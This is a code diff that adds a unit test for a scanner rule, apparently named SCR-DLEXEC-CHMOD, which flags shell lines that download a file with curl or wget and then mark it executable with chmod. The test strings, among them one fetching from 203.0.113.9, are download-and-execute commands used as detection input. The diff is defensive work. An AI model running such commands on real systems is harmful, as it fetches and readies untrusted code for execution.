@@ -54,3 +54,19 @@ test('a download and chmod split over lines is still found', () => {
   assert.ok(hit('curl http://203.0.113.9/x -o\nf && chmod +x f'));
   assert.ok(!hit('curl http://203.0.113.9/x -o f\n&& chmod +x f'));
 });
+
+test('the redirect choice and match length agree with the regex on chained redirects', () => {
+  const rule = RULES.find((r) => r.id === 'SCR-DLEXEC-CHMOD');
+  const cases = [
+    'curl -o a > b && chmod +x b',
+    'curl -o a -o b ; chmod +x b > log',
+    'curl > a > b > c && chmod +x c && chmod +x d',
+    'wget -O x >> y;chmod +x y',
+    'curl -o\n a && chmod +x a ; chmod +x b',
+    'curl a > b\ncurl c > d && chmod +x d'
+  ];
+  for (const t of cases) {
+    const a = rule.re.exec(t); const b = rule.scan(t);
+    assert.deepEqual(b && [b.index, b.len], a && [a.index, a[0].length], t);
+  }
+});
